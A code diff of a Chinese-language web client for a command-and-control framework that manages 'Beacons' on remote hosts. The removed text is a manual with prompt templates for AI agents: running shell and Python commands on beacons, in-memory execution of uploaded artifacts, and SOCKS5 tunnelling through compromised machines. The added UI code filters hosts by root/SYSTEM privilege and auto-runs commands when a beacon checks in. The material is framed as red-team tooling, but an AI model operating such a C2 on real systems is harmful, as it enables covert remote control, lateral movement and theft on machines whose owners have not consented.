-python3 {{AI_CLIENT}} --action proxy.beacon.select --args '{"mode":"fixed","beacon_id":"beacon_xxx"}'
-python3 {{AI_CLIENT}} --action proxy.connection.list
-python3 {{AI_CLIENT}} --action proxy.connection.close_all --args '{"beacon_id":"beacon_xxx"}'
-python3 {{AI_CLIENT}} --action proxy.logs --args '{"limit":100}'
-python3 {{AI_CLIENT}} --action proxy.beacon.stop --args '{"beacon_id":"beacon_xxx"}'
-python3 {{AI_CLIENT}} --action data_plane.access_logs --args '{"limit":100}'
-python3 {{AI_CLIENT}} --pending
-python3 {{AI_CLIENT}} --approve appr_xxx
-python3 {{AI_CLIENT}} --reject appr_xxx
-python3 {{AI_CLIENT}} --approve-all
-python3 {{AI_CLIENT}} --list-actions
-
-十四、可直接给 AI 的提示词模板
-1. “先调用 beacon.list，找出所有 online Beacon；不要猜测 ID。然后对 beacon_xxx 下发 pwd，轮询 task.show 直到 succeeded，最后只报告实际返回结果。”
-2. “对 beacon_xxx 执行 ls /tmp 和 whoami。任务必须串行，第一条完成并读取结果后再下发第二条。失败时报告真实错误。”
-3. “检查当前 pending 审批列表。你是 AI Approval Token：只审批 actor 为 ai 的操作，不能审批自己创建的操作。审批前先 approval.show 查看原始 Action。”
-4. “创建一个名为 DMZ 的分组，把下列 Beacon 加入：...。设置手动批量下发命令 pwd、whoami，但不要把它们设置为自动执行。”
-5. “调用 auto.global.get 查看全舰队自动命令。若我提供新顺序，先确认每行命令，再调用 auto.global.set 保存。”
-6. “先查 data_plane.get 和 file.artifact.list。确认数据面 listening 后，对 beacon_xxx 执行 file.memexec 使用 artifact_id=file_xxx，compress=true，timeout=60；轮询 task.show 并报告 output、memory_only、loader、exit_code 和 sha256。”
-7. “不要执行任何写操作，先只读检查 server.status、beacon.list、task.list、approval.pending、data_plane.get、data_plane.access_logs，并给出系统当前状态和风险点。”
-8. “如果 task.show 返回 queued 超过预期，停止轮询并说明 Beacon 可能离线或未回连；不要声称任务已执行。”
-9. “先用 beacon.list 确认 beacon_xxx 在线。然后使用 script.run 下发下面这段 Python 代码，轮询 task.show 直到结束，分别报告 output、result.data 和 error：<粘贴 Python 代码>。”
-10. “先查 plugin.list，过滤 manifest.onboarding=true 的插件。使用返回的 name 英文 ID 添加一条上线校验规则，不要使用 display_name；添加后重新 onboard.rules.list 核对。”
-11. “调用 proxy.get 读取当前 SOCKS5 代理状态。若 running=false，先说明需要启动代理，待我确认后调用 proxy.start。仅在 beacon_xxx 在线时调用 proxy.beacon.start，轮询 proxy.get 直到该 Beacon 的 tunnels>=1 且 connected=true，最后报告 socks.public_url、username、password、tunnel.public_url、routing、任务 ID 和隧道数；不要猜测端口或用旧密码。”
-12. “把 SOCKS5 默认路由切到 beacon_xxx：先 proxy.get 确认该 Beacon 已连接隧道，再 proxy.beacon.select mode=fixed, beacon_id=beacon_xxx；然后 proxy.connection.list 列出当前连接并说明现有 TCP 连接不会自动迁移；不要擅自关闭连接。”
-13. “只读检查 proxy.logs(limit=200) 和 proxy.get，定位最近一次 SOCKS 认证失败或路由失败的原因，报告时间、事件名、客户端目标、Beacon 和建议；不要修改配置或停止隧道。”
-14. “清理本次测试的 SOCKS 会话：仅对 beacon_xxx 调用 proxy.connection.close_all 和 proxy.beacon.stop，再调用 proxy.beacon.status 确认 tunnels=0；不要执行 proxy.stop，不要影响其它 Beacon 或其它连接。”
-
-十五、重点：AI 如何下发 Python 代码并执行
-首选 Action 是 script.run，不要把多行 Python 塞进普通 shell 命令。
-
-1. 先确认 Beacon 在线：
-   {"action":"beacon.list","args":{}}
-
-2. 准备 Python 源码：
-   print("hello from python")
-   import os
-   print("cwd=", os.getcwd())
-   __result__ = {"ok": True, "cwd": os.getcwd()}
-
-3. 调用 script.run：
-   {
-     "action":"script.run",
-     "args":{
-       "beacon_id":"beacon_xxx",
-       "source":"print(\\"hello\\")\\nimport os\\nprint(\\"cwd=\\", os.getcwd())\\n__result__={\\"ok\\":True,\\"cwd\\":os.getcwd()}"
-     }
-   }
-   source 是 JSON 字符串，换行必须使用 \\n 转义；不要使用反引号或 JSON 注释。
-
-4. 记录返回的 Task ID（例如 task_xxx）。
-
-5. 轮询：
-   {"action":"task.show","args":{"task_id":"task_xxx"}}
-   状态：queued -> dispatched -> succeeded / failed / cancelled
-
-6. 读取：
-   - 标准输出：data.output
-   - 结构化结果：data.result.data
-   - 错误：data.error
-   - 状态：data.status
-
-重要规则：
-- AI 必须先确认 Beacon online，再调用 script.run。
-- Python 注释会被服务端自动剥离；不要依赖注释传参。
-- script.run 是异步拉取模式，必须 task.show 轮询。
-- queued 表示尚未执行，不能报告为已执行。
-- per_action 模式下写操作可能返回 approval_required，等待审批后继续轮询原 Task ID。
-- 单次任务载荷 20KB 限制；大文件使用 file.upload_chunk / file.collect / file.push。
-- 不要在 Python 中读取或输出 Token。
-- 执行结果必须按实际 output/error 报告。
-
-十六、本地 Web 功能与 AI Agent 技能
-- 本地 Web 客户端（默认 61323）负责浏览器界面，包括文件管理、访问日志展示、记事本与绘图、审批、插件管理和内置 AI Agent 配置。
-- 记事本与绘图属于本地浏览器功能，不通过控制面 /api/action 暴露，也不应被 AI 当作 C2 控制 Action 调用。
-- 红队笔记可以在记事本页面标记为“作为 AI Skill 注入 Agent 系统提示词”；启用后会注入内置 AI Agent 的 system prompt，供 Agent 作为 playbook/skill 使用。
-- AI 模式页面可以配置内置 Agent 的接口、角色提示词、长期记忆和 Skills。
-- 浏览器“上传文件到服务端”与“服务端文件内存执行”均通过本地 Web 鉴权代理到控制面；AI 如需操作服务端文件，应直接使用 file.artifact.*、file.push、file.collect、file.memexec。
-- 绘图编辑器支持流程图/网络拓扑、节点拖动、快速连线、文字编辑、自由画笔、撤销重做、滚轮缩放、画布居中、自动扩展画布和每秒自动保存；这些操作不属于 AI C2 Action。
-
-十七、结果报告格式
-建议 AI 固定输出：
-- 使用的 Action
-- 目标 Beacon ID
-- Task ID
-- 最终状态
-- 实际输出摘要
-- 错误（如有）
-- 未执行/未确认的事项
-- 若涉及 SOCKS5：额外报告 socks.public_url、tunnel.public_url、routing.mode/default_beacon_id、已连接 Beacon ID、隧道数、活跃连接数，以及是否发生密码/路由变更（未获授权时不要回显密码）
-`;
+正在从服务端加载 AI 操作手册与自助帮助接口…`;
 
 class ApprovalRequiredError extends Error {
   constructor(approval) {
@@ -675,6 +166,25 @@ function CopyButton({ text, children = '复制' }) {
     setTimeout(() => setState('idle'), 1800)
   }
   return <button className="ghost copy-button" onClick={copy}>{state === 'copied' ? '已复制' : state === 'failed' ? '复制失败' : children}</button>
+}
+
+function BeaconIdCopyButton({ beaconId }) {
+  const [state, setState] = useState('idle')
+  const copy = async (event) => {
+    event?.stopPropagation?.()
+    const ok = await copyText(String(beaconId || ''))
+    setState(ok ? 'copied' : 'failed')
+    setTimeout(() => setState('idle'), 1600)
+  }
+  const label = state === 'copied' ? '已复制' : state === 'failed' ? '复制失败' : '复制ID'
+  return <button
+    type="button"
+    className={`link beacon-copy-id-button ${state}`}
+    title={`复制 Beacon ID：${beaconId || '—'}`}
+    onClick={copy}
+    onKeyDown={e => e.stopPropagation()}
+    onDragStart={e => e.stopPropagation()}
+  >{label}</button>
 }
 
 function Status({ status }) {
@@ -842,7 +352,246 @@ function CockpitHud({ beacons, taskSummary, listeners, approvalSummary, status }
   </section>
 }
 
-function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners, approvalSummary, openBeacon, refresh }) {
+function buildPageButtonItems(pageCount, currentPage, prefix = 'pg') {
+  if (pageCount <= 7) {
+    return Array.from({ length: pageCount }, (_, index) => ({ type: 'page', page: index + 1, key: `${prefix}-${index + 1}` }))
+  }
+  const wanted = new Set([1, pageCount, currentPage - 2, currentPage - 1, currentPage, currentPage + 1, currentPage + 2])
+  const pages = [...wanted].filter(page => page >= 1 && page <= pageCount).sort((a, b) => a - b)
+  const items = []
+  pages.forEach((page, index) => {
+    if (index > 0 && page - pages[index - 1] > 1) items.push({ type: 'gap', key: `${prefix}-gap-${page}` })
+    items.push({ type: 'page', page, key: `${prefix}-${page}` })
+  })
+  return items
+}
+
+function ListPagination({ currentPage, pageCount, pageSize, onPageSizeChange, pageInput, onPageInputChange, onJump, onPageChange, summary, className = '', unit = '条' }) {
+  const safeCount = Math.max(1, Number(pageCount) || 1)
+  const safePage = Math.min(Math.max(1, Number(currentPage) || 1), safeCount)
+  const items = buildPageButtonItems(safeCount, safePage)
+  return <div className={`access-pagination ${className}`.trim()}>
+    <div className="access-page-summary">{summary}</div>
+    <label className="access-page-size">每页<select value={pageSize} onChange={e => onPageSizeChange(Number(e.target.value))}>{LIST_PAGE_SIZES.map(size => <option value={size} key={size}>{size}</option>)}</select>{unit}</label>
+    <div className="access-page-nav">
+      <button className="access-page-btn" onClick={() => onPageChange(Math.max(1, safePage - 1))} disabled={safePage <= 1}>上一页</button>
+      {items.map(item => item.type === 'gap'
+        ? <span className="access-page-gap" key={item.key}>…</span>
+        : <button key={item.key} className={`access-page-btn ${item.page === safePage ? 'active' : ''}`} onClick={() => onPageChange(item.page)}>{item.page}</button>)}
+      <button className="access-page-btn" onClick={() => onPageChange(Math.min(safeCount, safePage + 1))} disabled={safePage >= safeCount}>下一页</button>
+    </div>
+    <div className="access-page-jump">
+      <span>跳至</span>
+      <input type="number" min="1" max={safeCount} value={pageInput} onChange={e => onPageInputChange(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); onJump(pageInput) } }} />
+      <button className="access-page-btn" onClick={() => onJump(pageInput)}>跳转</button>
+    </div>
+  </div>
+}
+
+const BEACON_PRIVILEGE_FILTER_OPTIONS = [
+  ['all', '全部权限'],
+  ['user', '普通用户'],
+  ['root', 'root'],
+  ['administrator', '管理员'],
+  ['system', 'SYSTEM'],
+]
+
+const AUTO_PRIVILEGE_OPTIONS = [
+  ['all', '全部权限'],
+  ['user', '普通用户'],
+  ['privileged', '高权限（root / Administrator / SYSTEM）'],
+  ['root', '仅 root'],
+  ['administrator', '仅 Administrator'],
+  ['system', '仅 SYSTEM'],
+]
+
+const GROUP_COLOR_FILTER_OPTIONS = [
+  ['all', '全部颜色'],
+  ['default', '默认灰'],
+  ...BEACON_MARKER_COLORS.filter(item => item.value.toLowerCase() !== BEACON_MARKER_DEFAULT_COLOR.toLowerCase()).map(item => [item.value, item.name]),
+  ['custom', '自定义颜色'],
+]
+
+const EMPTY_GROUP_LIST_FILTERS = { hostname: '', username: '', platform: 'all', privilege: 'all', status: 'all', color: 'all' }
+
+function beaconPrivilegeLevel(beacon) {
+  const raw = String(beacon?.privilege_level || beacon?.privilege || '').trim().toLowerCase()
+  if (['user', 'normal', '普通用户'].includes(raw)) return 'user'
+  if (raw === 'root') return 'root'
+  if (['administrator', 'admin'].includes(raw)) return 'administrator'
+  if (raw === 'system') return 'system'
+  const platform = String(beacon?.platform || '').trim().toLowerCase()
+  const username = String(beacon?.username || '').trim()
+  const low = username.toLowerCase()
+  if (platform === 'windows') {
+    if (['system', 'nt authority\\system', 'localsystem', 'local system'].includes(low) || low.endsWith('\\system')) return 'system'
+    if (['administrator', 'admin'].includes(low) || low.endsWith('\\administrator')) return 'administrator'
+    if (beacon?.is_admin === true) return 'administrator'
+    return 'user'
+  }
+  if (low === 'root' || String(beacon?.uid ?? beacon?.euid ?? '') === '0' || beacon?.is_admin === true) return 'root'
+  return 'user'
+}
+
+function beaconPrivilegeLabel(level) {
+  return ({ user: '普通用户', root: 'root', administrator: '管理员', system: 'SYSTEM' })[level] || level || '—'
+}
+
+function beaconMatchesGroupFilters(beacon, filters, colorFor) {
+  if (!beacon) return false
+  const query = filters || EMPTY_GROUP_LIST_FILTERS
+  const hostname = String(beacon.hostname || '').toLowerCase()
+  const username = String(beacon.username || '').toLowerCase()
+  if (query.hostname.trim() && !hostname.includes(query.hostname.trim().toLowerCase())) return false
+  if (query.username.trim() && !username.includes(query.username.trim().toLowerCase())) return false
+  const platform = String(beacon.platform || '').toLowerCase()
+  if (query.platform !== 'all' && platform !== query.platform) return false
+  if (query.privilege !== 'all' && beaconPrivilegeLevel(beacon) !== query.privilege) return false
+  if (query.status !== 'all') {
+    const online = String(beacon.status || '').toLowerCase() === 'online'
+    if ((query.status === 'online') !== online) return false
+  }
+  if (query.color !== 'all') {
+    const current = String(colorFor?.(beacon.id) || BEACON_MARKER_DEFAULT_COLOR).toLowerCase()
+    if (query.color === 'default') {
+      if (current !== BEACON_MARKER_DEFAULT_COLOR.toLowerCase()) return false
+    } else if (query.color === 'custom') {
+      if (BEACON_MARKER_COLORS.some(item => item.value.toLowerCase() === current)) return false
+    } else if (current !== String(query.color).toLowerCase()) {
+      return false
+    }
+  }
+  return true
+}
+
+function autoFilterStateFromTask(task) {
+  const raw = task?.filters || {}
+  const asList = (value, fallback) => {
+    if (Array.isArray(value)) return value.map(item => String(item || '').trim()).filter(Boolean)
+    if (value !== undefined && value !== null && String(value).trim()) return String(value).split(/[\n,]+/).map(item => item.trim()).filter(Boolean)
+    if (fallback !== undefined) return asList(fallback)
+    return []
+  }
+  const platforms = asList(raw.platforms, raw.platform).map(item => item.toLowerCase())
+  const privileges = asList(raw.privileges, raw.privilege).map(item => item.toLowerCase())
+  let privilege = 'all'
+  if (privileges.length) {
+    const high = ['root', 'administrator', 'system']
+    if (privileges.length === 3 && high.every(item => privileges.includes(item))) privilege = 'privileged'
+    else if (privileges.length === 1 && ['user', ...high].includes(privileges[0])) privilege = privileges[0]
+    else privilege = 'privileged'
+  }
+  const protocols = asList(raw.protocols, raw.protocol).map(item => item.toLowerCase())
+  return {
+    platform: platforms.length === 1 ? platforms[0] : 'all',
+    privilege,
+    username: asList(raw.usernames, raw.username).join(', '),
+    hostname: asList(raw.hostnames, raw.hostname).join(', '),
+    protocol: protocols.length === 1 ? protocols[0] : 'all',
+  }
+}
+
+function autoFilterPayload(filters) {
+  const raw = filters || {}
+  const out = {}
+  const splitPatterns = (value) => String(value || '').split(/[\n,]+/).map(item => item.trim()).filter(Boolean)
+  if (raw.platform && raw.platform !== 'all') out.platforms = [raw.platform]
+  if (raw.privilege && raw.privilege !== 'all') {
+    out.privileges = raw.privilege === 'privileged' ? ['root', 'administrator', 'system'] : [raw.privilege]
+  }
+  const usernames = splitPatterns(raw.username)
+  if (usernames.length) out.usernames = usernames
+  const hostnames = splitPatterns(raw.hostname)
+  if (hostnames.length) out.hostnames = hostnames
+  if (raw.protocol && raw.protocol !== 'all') out.protocols = [raw.protocol]
+  return out
+}
+
+function emptyAutoCommandRow() {
+  return { command: '', filters: { platform: 'all', privilege: 'all', username: '', hostname: '', protocol: 'all' } }
+}
+
+function BeaconDualList({ side, title, items, selectedIds, colorFor, onAdd, onRemove, onSetColor }) {
+  const [filters, setFilters] = useState(EMPTY_GROUP_LIST_FILTERS)
+  const [page, setPage] = useState(1)
+  const [pageSize, setPageSize] = useState(DEFAULT_LIST_PAGE_SIZE)
+  const [pageInput, setPageInput] = useState('1')
+  const selectedSet = useMemo(() => new Set(selectedIds || []), [selectedIds])
+  const filteredItems = useMemo(
+    () => (items || []).filter(beacon => beaconMatchesGroupFilters(beacon, filters, colorFor)),
+    [items, filters, colorFor],
+  )
+  const pageCount = Math.max(1, Math.ceil(filteredItems.length / pageSize))
+  const currentPage = Math.min(Math.max(1, page), pageCount)
+  const pagedItems = filteredItems.slice((currentPage - 1) * pageSize, currentPage * pageSize)
+  const jumpPage = (value) => {
+    const parsed = Math.floor(Number(value))
+    if (!Number.isFinite(parsed)) return
+    setPage(Math.min(Math.max(1, parsed), pageCount))
+  }
+  useEffect(() => { setPage(1) }, [filters, pageSize])
+  useEffect(() => { if (page !== currentPage) setPage(currentPage) }, [page, currentPage])
+  useEffect(() => { setPageInput(String(currentPage)) }, [currentPage])
+  const filtersDirty = JSON.stringify(filters) !== JSON.stringify(EMPTY_GROUP_LIST_FILTERS)
+  const updateFilter = (key, value) => setFilters(prev => ({ ...prev, [key]: value }))
+  const emptyMessage = !items?.length
+    ? (side === 'candidate' ? '没有可加入分组的 Beacon。' : '当前分组还没有成员。')
+    : '没有符合筛选条件的 Beacon。'
+  return <section className={`group-list-panel group-list-panel-${side}`}>
+    <div className="group-list-panel-head">
+      <div><div className="eyebrow">{side === 'candidate' ? 'CANDIDATES' : 'CURRENT MEMBERS'}</div><h3>{title}<small>{filteredItems.length}/{items?.length || 0}</small></h3></div>
+      <button type="button" className="ghost" onClick={() => setFilters(EMPTY_GROUP_LIST_FILTERS)} disabled={!filtersDirty}>清空筛选</button>
+    </div>
+    <div className="group-list-filters">
+      <input value={filters.hostname} onChange={e => updateFilter('hostname', e.target.value)} placeholder="筛选主机名" aria-label={`${title}筛选主机名`} />
+      <input value={filters.username} onChange={e => updateFilter('username', e.target.value)} placeholder="筛选用户名" aria-label={`${title}筛选用户名`} />
+      <select value={filters.platform} onChange={e => updateFilter('platform', e.target.value)} aria-label={`${title}筛选平台`}><option value="all">全部平台</option><option value="linux">Linux</option><option value="windows">Windows</option></select>
+      <select value={filters.privilege} onChange={e => updateFilter('privilege', e.target.value)} aria-label={`${title}筛选权限`}>{BEACON_PRIVILEGE_FILTER_OPTIONS.map(([value, label]) => <option key={value} value={value}>{label}</option>)}</select>
+      <select value={filters.status} onChange={e => updateFilter('status', e.target.value)} aria-label={`${title}筛选状态`}><option value="all">全部状态</option><option value="online">在线</option><option value="offline">离线</option></select>
+      <select value={filters.color} onChange={e => updateFilter('color', e.target.value)} aria-label={`${title}筛选颜色`}>{GROUP_COLOR_FILTER_OPTIONS.map(([value, label]) => <option key={value} value={value}>{label}</option>)}</select>
+    </div>
+    <div className="group-dual-table-wrap">
+      <div className="table group-dual-table">
+        <div className="tr th"><span>颜色</span><span>主机</span><span>Beacon ID</span><span>用户名</span><span>回连 IP</span><span>平台</span><span>权限</span><span>状态</span><span>操作</span></div>
+        {pagedItems.map(beacon => {
+          const selected = selectedSet.has(beacon.id)
+          const level = beaconPrivilegeLevel(beacon)
+          return <div className={`tr group-dual-row ${selected && side === 'candidate' ? 'already-member' : ''}`} key={beacon.id}>
+            <span className="group-color-cell"><button type="button" className="beacon-color-swatch" style={{ backgroundColor: colorFor?.(beacon.id) || BEACON_MARKER_DEFAULT_COLOR }} title="点击修改标记颜色" aria-label={`修改 ${beacon.hostname || beacon.id} 的标记颜色`} onClick={() => onSetColor?.(beacon)} onKeyDown={e => e.stopPropagation()} onDragStart={e => e.stopPropagation()} /></span>
+            <span className="group-host-cell" title={beacon.note ? `${beacon.hostname || beacon.id} · ${beacon.note}` : (beacon.hostname || beacon.id)}>{beacon.hostname || beacon.id}</span>
+            <span className="mono beacon-id" title={beacon.id}>{beacon.id}</span>
+            <span>{beacon.username || '—'}</span>
+            <span className="mono">{beacon.remote_ip || beacon.client_ip || '—'}</span>
+            <span>{beacon.platform || '—'}</span>
+            <span><span className={`privilege-badge privilege-${level}`}>{beaconPrivilegeLabel(level)}</span></span>
+            <span><Status status={beacon.status} /></span>
+            <span className="quick-buttons">
+              {side === 'candidate'
+                ? (selected ? <button type="button" className="link" disabled>已加入</button> : <button type="button" className="link" onClick={() => onAdd?.(beacon.id)}>添加</button>)
+                : <button type="button" className="link danger" onClick={() => onRemove?.(beacon.id)}>移除</button>}
+            </span>
+          </div>
+        })}
+        {!pagedItems.length && <div className="empty">{emptyMessage}</div>}
+      </div>
+    </div>
+    <ListPagination
+      className="group-dual-pagination"
+      unit="个"
+      currentPage={currentPage}
+      pageCount={pageCount}
+      pageSize={pageSize}
+      onPageSizeChange={setPageSize}
+      pageInput={pageInput}
+      onPageInputChange={setPageInput}
+      onJump={jumpPage}
+      onPageChange={setPage}
+      summary={<>第 <strong>{currentPage}</strong> / {pageCount} 页 · 共 {filteredItems.length} 个 · 本页 {pagedItems.length} 个</>}
+    />
+  </section>
+}
+
+function Overview({ status, beacons, groups, globalAuto, defaultGroup, taskSummary, listeners, approvalSummary, openBeacon, activeBeaconId, refresh }) {
   const [showStashed, setShowStashed] = useState(false)
   const [dragBeaconId, setDragBeaconId] = useState('')
   const [dragOverBeaconId, setDragOverBeaconId] = useState('')
@@ -859,13 +608,40 @@ function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners,
   const [groupBatchText, setGroupBatchText] = useState('')
   const [groupMsg, setGroupMsg] = useState('')
   const [globalRows, setGlobalRows] = useState([])
+  const [globalRowsDirty, setGlobalRowsDirty] = useState(false)
   const [globalMsg, setGlobalMsg] = useState('')
+  const [defaultGroupId, setDefaultGroupId] = useState(defaultGroup?.group_id || '')
   const [dragIndex, setDragIndex] = useState(-1)
+  const [beaconColors, setBeaconColors] = useState(loadBeaconMarkerColors)
+  const [colorTarget, setColorTarget] = useState(null)
+  const [beaconPage, setBeaconPage] = useState(1)
+  const [beaconPageSize, setBeaconPageSize] = useState(DEFAULT_LIST_PAGE_SIZE)
+  const [beaconPageInput, setBeaconPageInput] = useState('1')
   const pageRef = useRef(null)
+  const beaconColor = useCallback((id) => beaconColors[id] || BEACON_MARKER_DEFAULT_COLOR, [beaconColors])
+  const setBeaconColor = (id, color) => setBeaconColors(prev => ({ ...prev, [id]: color }))
+  const resetBeaconColor = (id) => setBeaconColors(prev => { const next = { ...prev }; delete next[id]; return next })
+  useEffect(() => {
+    try { localStorage.setItem(BEACON_MARKER_STORAGE_KEY, JSON.stringify(beaconColors)) } catch { /* localStorage may be unavailable */ }
+  }, [beaconColors])
   const pageScrollRef = useRef(0)
   const activeGroup = groups.find(g => g.id === groupFilter)
   const visibleBeacons = beacons.filter(b => !b.stashed && (groupFilter === 'all' || activeGroup?.beacon_ids?.includes(b.id)))
   const stashedBeacons = beacons.filter(b => b.stashed)
+  const activeBeaconList = showStashed ? stashedBeacons : visibleBeacons
+  const beaconPageCount = Math.max(1, Math.ceil(activeBeaconList.length / beaconPageSize))
+  const beaconCurrentPage = Math.min(Math.max(1, beaconPage), beaconPageCount)
+  const pagedBeaconList = activeBeaconList.slice((beaconCurrentPage - 1) * beaconPageSize, beaconCurrentPage * beaconPageSize)
+  const pagedVisibleBeacons = showStashed ? [] : pagedBeaconList
+  const pagedStashedBeacons = showStashed ? pagedBeaconList : []
+  const jumpBeaconPage = (value) => {
+    const parsed = Math.floor(Number(value))
+    if (!Number.isFinite(parsed)) return
+    setBeaconPage(Math.min(Math.max(1, parsed), beaconPageCount))
+  }
+  useEffect(() => { setBeaconPage(1) }, [groupFilter, showStashed, beaconPageSize])
+  useEffect(() => { if (beaconPage !== beaconCurrentPage) setBeaconPage(beaconCurrentPage) }, [beaconPage, beaconCurrentPage])
+  useEffect(() => { setBeaconPageInput(String(beaconCurrentPage)) }, [beaconCurrentPage])
   const heartbeatAgo = (value) => {
     if (!value) return '—'
     const timestamp = Date.parse(value)
@@ -905,8 +681,15 @@ function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners,
     if (!selectedGroupId && groups.length && !creatingGroup) loadGroupEditor(groups[0])
   }, [groups, selectedGroupId, creatingGroup])
   useEffect(() => {
-    setGlobalRows((globalAuto?.tasks || []).map(task => task.command || task.plugin))
-  }, [globalAuto])
+    if (globalRowsDirty) return
+    setGlobalRows((globalAuto?.tasks || []).map(task => ({
+      command: task.command || task.plugin || '',
+      filters: autoFilterStateFromTask(task),
+    })))
+  }, [globalAuto, globalRowsDirty])
+  useEffect(() => {
+    setDefaultGroupId(defaultGroup?.group_id || '')
+  }, [defaultGroup?.group_id])
 
   const saveGroup = async () => {
     setGroupMsg('')
@@ -919,6 +702,19 @@ function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners,
       setGroupMsg(wasCreating ? '分组已创建' : '分组已更新')
       await refresh()
     } catch (err) { setGroupMsg(err.message) }
+  }
+  const saveDefaultGroup = async (groupId) => {
+    setDefaultGroupId(groupId)
+    try {
+      const saved = await action('group.default.set', { group_id: groupId })
+      setGroupMsg(saved?.group_id
+        ? `新上线 Beacon 将自动加入分组：${saved.group?.name || saved.group_id}`
+        : '已关闭新上线 Beacon 自动分组')
+      await refresh()
+    } catch (err) {
+      setGroupMsg(err.message)
+      setDefaultGroupId(defaultGroup?.group_id || '')
+    }
   }
   const deleteGroup = async () => {
     if (!selectedGroupId) return
@@ -939,11 +735,25 @@ function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners,
   }
   const toggleGroupBeacon = (id) => setGroupBeaconIds(prev => prev.includes(id) ? prev.filter(item => item !== id) : [...prev, id])
 
-  const updateGlobalRow = (index, value) => setGlobalRows(prev => prev.map((row, i) => i === index ? value : row))
-  const addGlobalRow = () => setGlobalRows(prev => [...prev, ''])
-  const removeGlobalRow = (index) => setGlobalRows(prev => prev.filter((_, i) => i !== index))
+  const updateGlobalRow = (index, value) => {
+    setGlobalRowsDirty(true)
+    setGlobalRows(prev => prev.map((row, i) => i === index ? { ...row, command: value } : row))
+  }
+  const updateGlobalFilter = (index, key, value) => {
+    setGlobalRowsDirty(true)
+    setGlobalRows(prev => prev.map((row, i) => i === index ? { ...row, filters: { ...(row.filters || {}), [key]: value } } : row))
+  }
+  const addGlobalRow = () => {
+    setGlobalRowsDirty(true)
+    setGlobalRows(prev => [...prev, emptyAutoCommandRow()])
+  }
+  const removeGlobalRow = (index) => {
+    setGlobalRowsDirty(true)
+    setGlobalRows(prev => prev.filter((_, i) => i !== index))
+  }
   const moveGlobalRow = (from, to) => {
     if (from === to || from < 0 || to < 0) return
+    setGlobalRowsDirty(true)
     setGlobalRows(prev => {
       const copy = [...prev]
       const [item] = copy.splice(from, 1)
@@ -954,8 +764,20 @@ function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners,
   const saveGlobalAuto = async () => {
     setGlobalMsg('')
     try {
-      const saved = await action('auto.global.set', { tasks: autoTasksFromText(globalRows.join('\n')) })
-      setGlobalMsg(`已保存 ${saved.tasks.length} 条全舰队自动命令，所有 Beacon 上线时执行`)
+      const tasks = globalRows.map(row => {
+        const command = String(row?.command || '').trim()
+        if (!command) return null
+        const parsed = commandArgs(command, '.')
+        return {
+          command,
+          plugin: parsed.cmd,
+          args: parsed.args,
+          filters: autoFilterPayload(row?.filters || {}),
+        }
+      }).filter(Boolean)
+      const saved = await action('auto.global.set', { tasks })
+      setGlobalRowsDirty(false)
+      setGlobalMsg(`已保存 ${saved.tasks.length} 条全舰队自动命令；每条命令仅对满足筛选条件的 Beacon 生效`)
       await refresh()
     } catch (err) { setGlobalMsg(err.message) }
   }
@@ -1005,6 +827,8 @@ function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners,
       await refresh()
     } catch (err) { setNoteError(err.message) } finally { setNoteBusy(false) }
   }
+  const groupCandidateBeacons = useMemo(() => beacons.filter(beacon => !beacon.stashed), [beacons])
+  const groupMemberBeacons = useMemo(() => groupBeaconIds.map(id => beacons.find(beacon => beacon.id === id)).filter(Boolean), [groupBeaconIds, beacons])
 
   return <div className="page" ref={pageRef} onScroll={onPageScroll}>
     <header className="page-head"><div><div className="eyebrow">BEACON FLEET / LOCAL CLIENT</div><h1>Beacon<span>_</span></h1><p>Beacon 舰队总控 · 心跳遥测 · 监听与载荷部署 · 插件化远程执行</p></div><button className="ghost" onClick={refresh}>刷新状态</button></header>
@@ -1020,66 +844,122 @@ function Overview({ status, beacons, groups, globalAuto, taskSummary, listeners,
       {showStashed ? <div className="stashed-roster">
         <div className="stashed-head"><span>收纳区</span><small>{stashedBeacons.length} BEACONS</small></div>
         <div className="table">
-          <div className="tr th"><span>主机</span><span>Beacon ID</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>首次上线</span><span>最后心跳</span><span>操作</span></div>
-          {stashedBeacons.map(b => <div className="tr beac-row" key={b.id} role="button" tabIndex={0} onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)}>
+          <div className="tr th"><span>主机</span><span>Beacon ID</span><span>用户名</span><span>回连IP</span><span>平台</span><span>权限</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>首次上线</span><span>最后心跳</span><span>操作</span><span>标记</span></div>
+          {pagedStashedBeacons.map(b => <div className={`tr beac-row ${activeBeaconId === b.id ? 'beacon-active' : ''}`} key={b.id} role="button" tabIndex={0} onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)}>
             <span className="host-cell"><span className="host-line"><span>{b.hostname}</span></span>{b.note && <small>{b.note}</small>}</span>
-            <span className="mono beacon-id" title={b.id}>{b.id}</span><span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span>{b.protocol}</span>
+            <span className="mono beacon-id" title={b.id}>{b.id}</span><span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span><span className={`privilege-badge privilege-${beaconPrivilegeLevel(b)}`}>{beaconPrivilegeLabel(beaconPrivilegeLevel(b))}</span></span><span>{b.protocol}</span>
             <span className="mono">{b.heartbeat_interval != null ? `${Math.round(b.heartbeat_interval)}s` : '—'}</span>
             <span><Status status={b.status} /></span><span className="mono" title={b.first_seen || ''}>{b.first_seen?.slice(0,16) || '—'}</span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
-            <span className="row-actions"><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, false) }}>恢复</button></span>
+            <span className="row-actions"><BeaconIdCopyButton beaconId={b.id} /><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, false) }}>恢复</button></span>
